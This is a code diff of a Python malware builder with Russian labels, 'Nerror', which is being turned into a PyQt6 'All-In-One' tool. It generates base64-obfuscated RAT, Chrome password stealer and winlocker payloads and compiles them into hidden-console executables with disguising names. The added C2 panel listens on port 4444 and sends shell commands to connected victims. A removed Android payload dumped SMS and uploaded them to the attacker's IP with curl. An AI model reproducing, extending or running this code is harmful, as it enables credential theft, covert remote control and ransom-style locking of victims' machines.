@@ -2,102 +2,183 @@ import os
 import sys
 import base64
 import subprocess
-import tkinter as tk
-from tkinter import messagebox, ttk
+import socket
+import threading
+from PyQt6.QtWidgets import (QApplication, QMainWindow, QWidget, QVBoxLayout, QHBoxLayout,
+                             QLabel, QLineEdit, QPushButton, QComboBox, QTabWidget,
+                             QTextEdit, QListWidget, QMessageBox)
+from PyQt6.QtCore import Qt, pyqtSignal
+from PyQt6.QtGui import QFont, QColor, QPalette
 
-class NerrorBuilder(tk.Tk):
+# --- ЦВЕТА И СТИЛИ (GLASSMORPHISM) ---
+STYLE = """
+QMainWindow, QWidget {
+    background-color: #0a0a0a;
+    color: #ffffff;
+    font-family: 'Segoe UI', sans-serif;
+    font-size: 14px;
+}
+QTabWidget::pane {
+    border: 1px solid rgba(155, 48, 255, 0.5);
+    border-radius: 15px;
+    background-color: rgba(20, 20, 20, 0.8);
+}
+QTabBar::tab {
+    background: transparent;
+    color: #888888;
+    padding: 10px 20px;
+    font-size: 16px;
+    font-weight: bold;
+}
+QTabBar::tab:selected {
+    color: #9b30ff;
+    border-bottom: 2px solid #9b30ff;
+}
+QLineEdit, QComboBox, QTextEdit, QListWidget {
+    background-color: rgba(255, 255, 255, 0.05);
+    border: 1px solid rgba(255, 255, 255, 0.2);
+    border-radius: 10px;
+    padding: 8px;
+    color: white;
+}
+QPushButton {
+    background-color: rgba(155, 48, 255, 0.2);
+    border: 1px solid #9b30ff;
+    border-radius: 10px;
+    padding: 10px;
+    font-weight: bold;
+    color: #ffffff;
+}
+QPushButton:hover {
+    background-color: rgba(155, 48, 255, 0.5);
+}
+"""
+
+class NerrorAllInOne(QMainWindow):
+    client_connected = pyqtSignal(str, socket.socket)
+
     def __init__(self):
         super().__init__()
-        self.title("Nerror Builder v2.0")
-        self.geometry("500x450")
-        self.configure(bg="#0a0a0a")
-        
-        style = ttk.Style(self)
-        style.theme_use("clam")
-        style.configure("TLabel", background="#0a0a0a", foreground="#ffffff", font=("Arial", 12))
-        style.configure("TButton", background="#1a1a1a", foreground="#ffffff", font=("Arial", 11))
-        style.configure("TCombobox", fieldbackground="#1a1a1a", background="#1a1a1a", foreground="#ffffff")
+        self.setWindowTitle("Nerror All-In-One")
+        self.resize(900, 600)
+        self.setStyleSheet(STYLE)
 
-        tk.Label(self, text="🐱 NERROR BUILDER", fg="#9b30ff", bg="#0a0a0a", font=("Arial", 18, "bold")).pack(pady=15)
+        self.clients = {}
+        self.selected_client = None
 
-        # Имя файла
-        tk.Label(self, text="Имя файла (без .exe):").pack()
-        self.name_entry = tk.Entry(self, width=30)
-        self.name_entry.pack(pady=5)
-        self.name_entry.insert(0, "system_update")
+        tabs = QTabWidget()
+        self.builder_tab = QWidget()
+        self.server_tab = QWidget()
 
-        # Выбор ОС
-        tk.Label(self, text="Целевая ОС:").pack(pady=(10,0))
-        self.os_var = tk.StringVar(value="Windows")
-        self.os_combo = ttk.Combobox(self, textvariable=self.os_var, values=["Windows", "Android"], state="readonly")
-        self.os_combo.pack(pady=5)
+        self.init_builder_ui()
+        self.init_server_ui()
 
-        # Выбор типа
-        tk.Label(self, text="Тип полезной нагрузки:").pack(pady=(10,0))
-        self.payload_var = tk.StringVar(value="RAT (Удаленный доступ)")
-        self.payload_combo = ttk.Combobox(self, textvariable=self.payload_var, values=[
-            "RAT (Удаленный доступ)",
-            "Stealer (Стиллер)",
-            "Winlocker (Блокировщик)"
-        ], state="readonly")
-        self.payload_combo.pack(pady=5)
+        tabs.addTab(self.builder_tab, "🛠 Builder")
+        tabs.addTab(self.server_tab, "💀 C2 Panel")
+        self.setCentralWidget(tabs)
 
-        # IP сервера
-        tk.Label(self, text="IP сервера (C2):").pack(pady=(10,0))
-        self.ip_entry = tk.Entry(self, width=30)
-        self.ip_entry.pack(pady=5)
-        self.ip_entry.insert(0, "127.0.0.1")
+    def init_builder_ui(self):
+        layout = QVBoxLayout()
+        title = QLabel("NERROR BUILDER")
+        title.setAlignment(Qt.AlignmentFlag.AlignCenter)
+        title.setStyleSheet("font-size: 24px; color: #9b30ff; font-weight: bold;")
+        layout.addWidget(title)
 
-        # Кнопка
-        self.build_btn = tk.Button(self, text="СОБРАТЬ ФАЙЛ", bg="#9b30ff", fg="white", font=("Arial", 12, "bold"), command=self.build)
-        self.build_btn.pack(pady=20)
+        self.name_entry = QLineEdit()
+        self.name_entry.setPlaceholderText("Имя файла (без .exe)")
+        layout.addWidget(self.name_entry)
 
-    def build(self):
-        target_os = self.os_var.get()
-        payload_type = self.payload_var.get()
-        ip = self.ip_entry.get()
-        filename = self.name_entry.get() or "payload"
+        self.os_combo = QComboBox()
+        self.os_combo.addItems(["Windows", "Android"])
+        layout.addWidget(self.os_combo)
+
+        self.payload_combo = QComboBox()
+        self.payload_combo.addItems(["RAT", "Stealer", "Winlocker"])
+        layout.addWidget(self.payload_combo)
+
+        self.ip_entry = QLineEdit()
+        self.ip_entry.setPlaceholderText("IP сервера (C2)")
+        layout.addWidget(self.ip_entry)
+
+        build_btn = QPushButton("СОБРАТЬ ФАЙЛ")
+        build_btn.clicked.connect(self.build_payload)
+        layout.addWidget(build_btn)
+
+        self.builder_tab.setLayout(layout)
+
+    def init_server_ui(self):
+        layout = QHBoxLayout()
+
+        # Левая панель
+        left_layout = QVBoxLayout()
+        left_layout.addWidget(QLabel("Connected Devices:"))
+        self.client_list = QListWidget()
+        self.client_list.itemClicked.connect(self.select_client)
+        left_layout.addWidget(self.client_list)
+        layout.addLayout(left_layout, 1)
+
+        # Правая панель
+        right_layout = QVBoxLayout()
+        right_layout.addWidget(QLabel("Terminal:"))
+        self.console = QTextEdit()
+        self.console.setReadOnly(True)
+        right_layout.addWidget(self.console)
+
+        cmd_layout = QHBoxLayout()
+        self.cmd_input = QLineEdit()
+        self.cmd_input.setPlaceholderText("Введите команду...")
+        self.cmd_input.returnPressed.connect(self.send_command)
+        cmd_layout.addWidget(self.cmd_input)
+
+        send_btn = QPushButton("Send")
+        send_btn.clicked.connect(self.send_command)
+        cmd_layout.addWidget(send_btn)
+        right_layout.addLayout(cmd_layout)
+
+        layout.addLayout(right_layout, 3)
+        self.server_tab.setLayout(layout)
+
+        # Запуск сервера
+        threading.Thread(target=self.start_server, daemon=True).start()
+        self.client_connected.connect(self.add_client)
+
+    def build_payload(self):
+        filename = self.name_entry.text() or "payload"
+        target_os = self.os_combo.currentText()
+        payload_type = self.payload_combo.currentText()
+        ip = self.ip_entry.text()
 
         if not ip:
-            messagebox.showerror("Ошибка", "Введите IP!")
+            QMessageBox.warning(self, "Ошибка", "Введите IP!")
             return
 
-        # Создаем временную папку для сборки
         os.makedirs("build_temp", exist_ok=True)
         payload_file = "build_temp/payload.py"
 
-        # Код полезной нагрузки
         if target_os == "Windows":
-            if "Winlocker" in payload_type:
+            if payload_type == "Winlocker":
                 code = self.get_winlocker()
-            elif "Stealer" in payload_type:
+            elif payload_type == "Stealer":
                 code = self.get_stealer(ip)
             else:
                 code = self.get_rat(ip)
-            
-            # Обфускация (Base64)
+
             encoded = base64.b64encode(code.encode('utf-8')).decode('utf-8')
             final_code = f"import base64\nexec(base64.b64decode('{encoded}').decode('utf-8'))\n"
-            
+
             with open(payload_file, "w", encoding="utf-8") as f:
                 f.write(final_code)
 
-            messagebox.showinfo("Сборка", "Компилируем EXE, подождите...")
-            
-            # Запуск pyinstaller (через py -m, чтобы работало без PATH)
+            QMessageBox.information(self, "Сборка", "Компилируем EXE, подождите...")
+
             try:
                 cmd = f"py -m PyInstaller --onefile --noconsole --name {filename} {payload_file}"
                 subprocess.run(cmd, shell=True, check=True)
-                messagebox.showinfo("Успех", f"Файл {filename}.exe готов в папке dist!")
+                QMessageBox.information(self, "Успех", f"Файл {filename}.exe в папке dist!")
             except Exception as e:
-                messagebox.showerror("Ошибка", f"Ошибка компиляции: {e}")
-
-        elif target_os == "Android":
-            # Для андроида создаем APK (упрощенно)
-            code = self.get_android_payload(ip)
-            with open(f"build_temp/{filename}.py", "w", encoding="utf-8") as f:
-                f.write(code)
-            messagebox.showinfo("Android", f"Скрипт {filename}.py сохранен. Для APK нужен Buildozer.")
+                QMessageBox.critical(self, "Ошибка", f"Ошибка компиляции: {e}")
+        else:
+            QMessageBox.information(self, "Android", "Сборка APK не поддерживается в этой версии.")
 
     def get_winlocker(self):
         return """
@@ -113,7 +194,6 @@ root.mainloop()
     def get_stealer(self, ip):
         return f"""
 import os, requests, base64
-# Собираем пароли Chrome
 user = os.getenv("USERPROFILE")
 login_data = os.path.join(user, "AppData", "Local", "Google", "Chrome", "User Data", "Default", "Login Data")
 if os.path.exists(login_data):
@@ -162,13 +242,41 @@ if __name__ == "__main__":
     connect()
 """
 
-    def get_android_payload(self, ip):
-        return f"""
-import os
-os.system("termux-sms-list > sms.txt")
-os.system("curl -F 'file=@sms.txt' http://{ip}/upload")
-"""
+    def start_server(self):
+        server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        server.bind(("0.0.0.0", 4444))
+        server.listen(5)
+        self.console.append("[*] Server listening on port 4444...")
+        
+        while True:
+            client, addr = server.accept()
+            self.client_connected.emit(str(addr[0]), client)
+
+    def add_client(self, ip, client_socket):
+        self.clients[ip] = client_socket
+        self.client_list.addItem(ip)
+        self.console.append(f"[+] New connection from {ip}")
+
+    def select_client(self, item):
+        self.selected_client = item.text()
+        self.console.append(f"[*] Selected {self.selected_client}")
+
+    def send_command(self):
+        if not self.selected_client:
+            return
+        cmd = self.cmd_input.text()
+        self.cmd_input.clear()
+        self.console.append(f"> {cmd}")
+        try:
+            sock = self.clients[self.selected_client]
+            sock.send(cmd.encode('utf-8'))
+            response = sock.recv(4096).decode('utf-8', errors='ignore')
+            self.console.append(response)
+        except Exception as e:
+            self.console.append(f"[!] Error: {e}")
 
 if __name__ == "__main__":
-    app = NerrorBuilder()
-    app.mainloop()
+    app = QApplication(sys.argv)
+    window = NerrorAllInOne()
+    window.show()
+    sys.exit(app.exec())
